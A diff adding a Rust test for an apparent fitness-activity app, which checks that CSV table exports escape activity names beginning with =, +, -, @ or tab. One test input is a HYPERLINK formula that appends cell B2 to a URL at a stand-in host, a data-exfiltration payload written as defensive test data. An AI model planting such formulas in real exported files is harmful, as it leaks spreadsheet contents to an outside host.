@@ -1668,6 +1668,45 @@ fn a_table_export_is_one_csv_of_a_row_an_activity_in_start_order() {
 }
 
 #[test]
+fn a_table_export_writes_a_name_a_spreadsheet_would_run_as_a_formula_as_text() {
+    let dir = tempfile::tempdir().unwrap();
+    let engine = two_rides_and_a_strength_session();
+    let cases = [
+        ("=1+1", "'=1+1"),
+        ("+x", "'+x"),
+        ("-10 min easy", "'-10 min easy"),
+        ("@x", "'@x"),
+        ("\tx", "'\tx"),
+        (
+            "=HYPERLINK(\"https://example.test/?\"&B2,\"Session\")",
+            "\"'=HYPERLINK(\"\"https://example.test/?\"\"&B2,\"\"Session\"\")\"",
+        ),
+        ("Lunch ride", "Lunch ride"),
+    ];
+    for (n, (name, written)) in cases.into_iter().enumerate() {
+        engine
+            .db
+            .execute(
+                "UPDATE activity_metrics SET name = ?2 WHERE activity_id = ?1",
+                params!["ride-b", name],
+            )
+            .unwrap();
+        let path = export(
+            &engine,
+            dir.path(),
+            &format!("table-{n}.csv"),
+            with_form(LibraryExportForm::Table),
+        );
+        let text = String::from_utf8(std::fs::read(&path).unwrap()).unwrap();
+        let row = text
+            .split("\r\n")
+            .find(|line| line.starts_with("ride-b,"))
+            .unwrap();
+        assert!(row.contains(&format!(",{written},")), "{name:?} wrote {row}");
+    }
+}
+
+#[test]
 fn a_table_export_honours_the_window_and_the_narrowing_and_counts_its_rows() {
     let dir = tempfile::tempdir().unwrap();
     let engine = two_rides_and_a_strength_session();
